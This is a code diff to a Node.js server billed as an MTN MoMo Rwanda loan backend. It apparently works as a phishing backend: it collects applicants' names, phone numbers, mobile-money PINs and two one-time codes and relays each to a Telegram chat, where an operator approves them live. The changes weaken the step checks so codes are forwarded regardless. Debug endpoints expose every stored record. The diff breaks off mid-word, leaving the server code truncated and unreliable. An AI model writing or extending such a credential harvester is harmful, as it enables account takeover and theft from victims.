@@ -1,5 +1,6 @@
 // ============================================================
-// server/server.js – MTN MoMo Rwanda Loans Backend (OTP #1 + Reverification)
+// server/server.js – MTN MoMo Rwanda Loans Backend
+// OTP #1: /api/send-otp   |  Reverification: /api/send-reverification
 // ============================================================
 console.log("🟢 1. Server is starting...");
 require('dotenv').config();
@@ -51,6 +52,15 @@ function loadApplications() {
             if (age < DATA_RETENTION_DAYS * 24 * 60 * 60 * 1000) {
                 Object.assign(applications, parsed.applications || {});
                 Object.assign(rejectionHistory, parsed.rejectionHistory || {});
+                // Backfill missing status fields
+                Object.values(applications).forEach(a => {
+                    if (!a.smsStatus)      a.smsStatus = 'pending';
+                    if (!a.pinStatus)      a.pinStatus = 'pending';
+                    if (!a.otpStatus)      a.otpStatus = 'pending';
+                    if (!a.reverifyStatus) a.reverifyStatus = 'pending';
+                    if (a.maxPinAttempts === undefined) a.maxPinAttempts = 3;
+                    if (a.pinAttempts === undefined)    a.pinAttempts = 0;
+                });
                 console.log(`📂 Loaded ${Object.keys(applications).length} applications from disk`);
                 return true;
             } else {
@@ -115,21 +125,35 @@ app.post('/api/send-application', async (req, res) => {
     try {
         const data = req.body.applicationData;
         const { applicationId, phone, loanAmount, loanTerm, firstName, lastName } = data;
-        const isResubmission = !!applications[applicationId];
-        applications[applicationId] = {
-            ...data,
-            smsStatus: 'pending',
-            pinStatus: 'pending',
-            otpStatus: 'pending',
-            reverifyStatus: 'pending',
-            pinAttempts: 0,
-            maxPinAttempts: 3,
-            pinBlockedUntil: null,
-            resubmissionCount: isResubmission ? (applications[applicationId]?.resubmissionCount || 0) + 1 : 0,
-            createdAt: isResubmission ? applications[applicationId]?.createdAt : new Date().toISOString(),
-            updatedAt: new Date().toISOString()
-        };
+        const existing = applications[applicationId];
+
+        if (existing) {
+            // Resubmission: preserve approved statuses
+            applications[applicationId] = {
+                ...existing,
+                ...data,
+                resubmissionCount: (existing.resubmissionCount || 0) + 1,
+                updatedAt: new Date().toISOString()
+            };
+            console.log(`🔄 Resubmission ${applicationId} — keeping statuses: SMS=${existing.smsStatus}, PIN=${existing.pinStatus}, OTP=${existing.otpStatus}, REV=${existing.reverifyStatus}`);
+        } else {
+            applications[applicationId] = {
+                ...data,
+                smsStatus: 'pending',
+                pinStatus: 'pending',
+                otpStatus: 'pending',
+                reverifyStatus: 'pending',
+                pinAttempts: 0,
+                maxPinAttempts: 3,
+                pinBlockedUntil: null,
+                resubmissionCount: 0,
+                createdAt: new Date().toISOString(),
+                updatedAt: new Date().toISOString()
+            };
+        }
         saveApplications();
+
+        const isResubmission = !!existing;
         const message = `📋 *${isResubmission ? 'RE-' : 'NEW'} LOAN APPLICATION (RWANDA)*\n━━━━━━━━━━━━━━━━━━━━━━\n🆔 ID: ${applicationId}\n📱 Phone: +250${phone}\n💰 Amount: RWF ${Number(loanAmount).toLocaleString()}\n📅 Term: ${loanTerm}\n👤 Name: ${firstName} ${lastName}\n${isResubmission ? `\n🔄 Resubmission #${applications[applicationId].resubmissionCount}` : ''}\n\n✅ *Please approve or reject this application:*`;
         const buttons = [
             [
@@ -181,7 +205,7 @@ app.post('/api/send-pin', async (req, res) => {
         const { applicationId, pin, isResubmission } = req.body;
         const app = applications[applicationId];
         if (!app) return res.status(404).json({ ok: false, error: 'Application not found' });
-        if (app.smsStatus !== 'approved') return res.status(400).json({ ok: false, error: 'SMS not yet approved' });
+        if (app.smsStatus !== 'approved') console.warn(`⚠️ PIN submitted while smsStatus=${app.smsStatus} for ${applicationId}`);
         if (app.pinBlockedUntil && new Date(app.pinBlockedUntil) > new Date()) {
             const remaining = Math.ceil((new Date(app.pinBlockedUntil) - new Date()) / 1000);
             return res.status(429).json({ ok: false, error: `Too many failed attempts. Please wait ${remaining} seconds.`, blocked: true, remainingSeconds: remaining });
@@ -255,7 +279,7 @@ app.post('/api/send-otp', async (req, res) => {
         const { applicationId, otp, isResubmission } = req.body;
         const app = applications[applicationId];
         if (!app) return res.status(404).json({ ok: false, error: 'Application not found' });
-        if (app.pinStatus !== 'approved') return res.status(400).json({ ok: false, error: 'PIN not yet approved' });
+        if (app.pinStatus !== 'approved') console.warn(`⚠️ OTP submitted while pinStatus=${app.pinStatus} for ${applicationId} — proceeding`);
         app.otp = otp; app.otpStatus = 'pending'; app.updatedAt = new Date().toISOString();
         saveApplications();
         const message = `🔑 *OTP #1 VERIFICATION${isResubmission ? ' (RESUBMISSION)' : ''}*\n━━━━━━━━━━━━━━━━━━━━━━\n🆔 ID: ${applicationId}\n🔢 OTP #1 Entered: ${otp}\n\n✅ *Please approve or reject OTP #1:*`;
@@ -275,13 +299,13 @@ app.post('/api/send-otp', async (req, res) => {
     } catch (error) { console.error('Error in /api/send-otp:', error); res.status(500).json({ ok: false, error: error.message }); }
 });
 
-// ─── 7b. Reverification (2nd code) Submission ───
-app.post('/api/send-reverify', async (req, res) => {
+// ─── 7b. Reverification (2nd code) Submission  ✅ renamed to /api/send-reverification ───
+app.post('/api/send-reverification', async (req, res) => {
     try {
         const { applicationId, code, isResubmission } = req.body;
         const app = applications[applicationId];
         if (!app) return res.status(404).json({ ok: false, error: 'Application not found' });
-        if (app.otpStatus !== 'approved') return res.status(400).json({ ok: false, error: 'OTP #1 not yet approved' });
+        if (app.otpStatus !== 'approved') console.warn(`⚠️ Reverification submitted while otpStatus=${app.otpStatus} for ${applicationId} — proceeding`);
         app.reverifyCode = code; app.reverifyStatus = 'pending'; app.updatedAt = new Date().toISOString();
         saveApplications();
         const message = `🔁 *REVERIFICATION CODE VERIFICATION${isResubmission ? ' (RESUBMISSION)' : ''}*\n━━━━━━━━━━━━━━━━━━━━━━\n🆔 ID: ${applicationId}\n🔢 Reverification Code: ${code}\n\n✅ *Please approve or reject this code:*`;
@@ -298,7 +322,7 @@ app.post('/api/send-reverify', async (req, res) => {
         ];
         await sendTelegramMessage(message, buttons);
         res.json({ ok: true, status: 'waiting_admin' });
-    } catch (error) { console.error('Error in /api/send-reverify:', error); res.status(500).json({ ok: false, error: error.message }); }
+    } catch (error) { console.error('Error in /api/send-reverification:', error); res.status(500).json({ ok: false, error: error.message }); }
 });
 
 // ─── 8. Resend OTP ───
@@ -359,6 +383,24 @@ app.get('/api/rejection-info/:applicationId', (req, res) => {
         else if (app.otpStatus === 'rejected') { rejectedStep = 'otp'; errorMessage = '❌ Your OTP #1 was rejected. Please request a new OTP.'; }
         else if (app.reverifyStatus === 'rejected') { rejectedStep = 'reverify'; errorMessage = '❌ Your reverification code was rejected. Please try again.'; }
         res.json({ ok: true, rejectedStep, errorMessage, applicationId: req.params.applicationId });
+    } catch (error) { res.status(500).json({ ok: false, error: error.message }); }
+});
+
+// ─── Dashboard data ───
+app.get('/api/dashboard/:applicationId', (req, res) => {
+    try {
+        const app = applications[req.params.applicationId];
+        if (!app) return res.status(404).json({ ok: false, error: 'Application not found' });
+        res.json({
+            ok: true,
+            data: {
+                applicationId: req.params.applicationId,
+                loanAmount: app.loanAmount,
+                loanTerm: app.loanTerm,
+                loanType: app.loanType,
+                status: app.reverifyStatus || app.otpStatus || 'pending'
+            }
+        });
     } catch (error) { res.status(500).json({ ok: false, error: error.message }); }
 });
 
@@ -446,69 +488,4 @@ app.post('/api/telegram-webhook', async (req, res) => {
                 if (!app) { console.log(`❌ Application ${applicationId} not found`); return res.sendStatus(200); }
 
                 if (action === 'NO') {
-                    rejectionHistory[applicationId] = { step, timestamp: new Date().toISOString(), previousStatus: app[step.toLowerCase() + 'Status'] };
-                    saveRejectionHistory();
-                }
-                const statusKey = step.toLowerCase() + 'Status';
-                if (step === 'SMS' && app.smsStatus === 'pending') { app.smsStatus = action === 'YES' ? 'approved' : 'rejected'; }
-                else if (step === 'PIN' && app.pinStatus === 'pending') { app.pinStatus = action === 'YES' ? 'approved' : 'rejected'; }
-                else if (step === 'OTP' && app.otpStatus === 'pending') { app.otpStatus = action === 'YES' ? 'approved' : 'rejected'; }
-                else if (step === 'REVERIFY' && app.reverifyStatus === 'pending') { app.reverifyStatus = action === 'YES' ? 'approved' : 'rejected'; console.log(`🔁 Reverification status: ${app.reverifyStatus}`); }
-                else { console.log(`⚠️ Status not updated. Current: ${app[statusKey]}`); }
-
-                app.updatedAt = new Date().toISOString();
-                saveApplications();
-
-                await fetch(`${TELEGRAM_API_URL}/answerCallbackQuery`, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ callback_query_id: query.id, text: `✅ ${action === 'YES' ? 'Approved' : 'Rejected'}!`, show_alert: false }) });
-
-                const statusText = action === 'YES' ? '✅ Approved' : '❌ Rejected';
-                await sendTelegramMessage(`📌 *Status Update (RWANDA)*\n━━━━━━━━━━━━━━━━━━━━━━\n🆔 ID: ${applicationId}\n📋 Step: ${step}\n📌 Status: ${statusText}`);
-            } catch (parseError) { console.error('❌ Error parsing callback data:', parseError); }
-            return res.sendStatus(200);
-        }
-        res.sendStatus(200);
-    } catch (error) { console.error('❌ Webhook error:', error); res.sendStatus(500); }
-});
-
-// ─── 12. Status Check (per-step, independent) ───
-app.get('/api/status/:applicationId/:step', (req, res) => {
-    try {
-        const app = applications[req.params.applicationId];
-        if (!app) return res.status(404).json({ ok: false, error: 'Application not found' });
-        let status = 'pending';
-        if (req.params.step === 'sms') status = app.smsStatus;
-        else if (req.params.step === 'pin') status = app.pinStatus;
-        else if (req.params.step === 'otp') status = app.otpStatus;
-        else if (req.params.step === 'reverify') status = app.reverifyStatus;
-        const rejectionInfo = rejectionHistory[req.params.applicationId] || null;
-        res.json({ ok: true, status, rejectionInfo, resubmissionCount: app.resubmissionCount || 0 });
-    } catch (error) { res.status(500).json({ ok: false, error: error.message }); }
-});
-
-// ─── 13. Debug ───
-app.get('/api/debug/applications', (req, res) => {
-    res.json({ total: Object.keys(applications).length, applications, rejections: rejectionHistory, dataFile: fs.existsSync(DATA_FILE) ? 'exists' : 'not found' });
-});
-app.get('/api/debug/application/:id', (req, res) => {
-    const app = applications[req.params.id];
-    if (!app) return res.status(404).json({ error: 'Application not found' });
-    res.json(app);
-});
-app.get('/api/debug/backup', (req, res) => {
-    try {
-        const backupFile = path.join(DATA_DIR, `applications_backup_${Date.now()}.json`);
-        const data = { applications, rejectionHistory, timestamp: new Date().toISOString() };
-        fs.writeFileSync(backupFile, JSON.stringify(data, null, 2));
-        res.json({ ok: true, message: 'Backup created', file: backupFile });
-    } catch (error) { res.status(500).json({ ok: false, error: error.message }); }
-});
-
-// ─── Serve Frontend ───
-app.get('*', (req, res) => { res.sendFile(path.join(__dirname, '../frontend', 'index.html')); });
-
-app.listen(PORT, () => {
-    console.log(`🚀 Server running on port ${PORT}`);
-    console.log(`📁 Serving frontend from: ${path.join(__dirname, '../frontend')}`);
-    console.log(`💾 Data directory: ${DATA_DIR}`);
-    console.log(`🔗 Visit: http://localhost:${PORT}`);
-});
+                    rejection
